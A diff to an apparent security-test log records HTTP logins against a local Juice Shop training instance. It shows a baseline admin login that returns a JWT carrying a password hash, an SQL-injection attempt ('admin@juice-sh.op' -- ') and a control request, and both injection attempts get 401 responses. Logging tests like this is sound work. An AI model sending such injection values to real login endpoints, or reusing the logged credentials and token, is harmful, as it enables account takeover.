@@ -112,3 +112,60 @@ Connection: keep-alive
 Keep-Alive: timeout=5
 
 Invalid email or password.
+
+--- F2 BASELINE (2026-11-28T17:53:50Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"admin@juice-sh.op","password":"admin123"}
+RESPONSE:
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-bafLfewXnLJQZKhUKe+BcWiqEhQ"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 17:53:50 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOCAxNzo0ODo0MC45MTUgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOCAxNzo0ODo0MC45MTUgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU4ODg0MzF9.ferVIbRizk7NCP26a3s0VZLAbRVLHw_ug83-5oD9_F1KxCGunasw4-GC_jD9PgkRwVfFACC2zl4liI4ZKo6Z0yVjeTlxq8gaw1l0U4rh0-Y8zz7TLmzHZONEzXPYyqvQOQpmDSiZ7N9g7RgYAp6ZoTRnwfgQlZm2WrjzBqzd3II","bid":1,"umail":"admin@juice-sh.op"}}
+
+--- F2 EXPLOIT (2026-11-28T17:53:50Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"admin@juice-sh.op' -- ","password":"x"}
+RESPONSE:
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 17:53:50 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Invalid email or password.
+
+--- F2 CONTROL (2026-11-28T17:53:50Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"nobody@nowhere.tld' -- ","password":"x"}
+RESPONSE:
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 17:53:50 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Invalid email or password.
